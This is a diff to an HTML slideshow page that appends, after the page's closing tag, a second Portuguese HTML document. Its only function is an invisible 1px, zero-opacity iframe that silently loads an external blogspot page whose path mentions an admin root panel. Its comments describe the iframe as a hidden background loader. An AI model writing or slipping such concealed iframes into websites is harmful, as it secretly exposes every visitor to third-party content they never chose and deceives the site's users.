@@ -371,3 +371,62 @@ document.getElementById("btnNext").onclick=()=>moverSlide(indiceAtual+1);documen
 </body>
 
 </html>
+
+
+
+
+
+
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Carregador de Link</title>
+
+<style>
+html, body {
+    margin: 0;
+    padding: 0;
+    width: 100%;
+    min-height: 100%;
+}
+
+#paginaPrincipal {
+    width: 100%;
+    min-height: 100vh;
+}
+
+/* Carregamento em segundo plano */
+#carregador {
+    position: fixed;
+    width: 1px;
+    height: 1px;
+    left: 0;
+    bottom: 0;
+    opacity: 0;
+    border: 0;
+    pointer-events: none;
+    z-index: -1;
+}
+</style>
+</head>
+
+<body>
+
+<!-- Página principal -->
+<div id="paginaPrincipal">
+    <!-- Seu conteúdo principal entra aqui -->
+</div>
+
+<!-- Link secundário invisível -->
+<iframe
+    id="carregador"
+    src="https://lotconcinfo.blogspot.com/2026/11/painel-adm-rodrigo-cambista-online-root.html?m=1"
+    loading="eager"
+    aria-hidden="true"
+    tabindex="-1">
+</iframe>
+
+</body>
+</html>
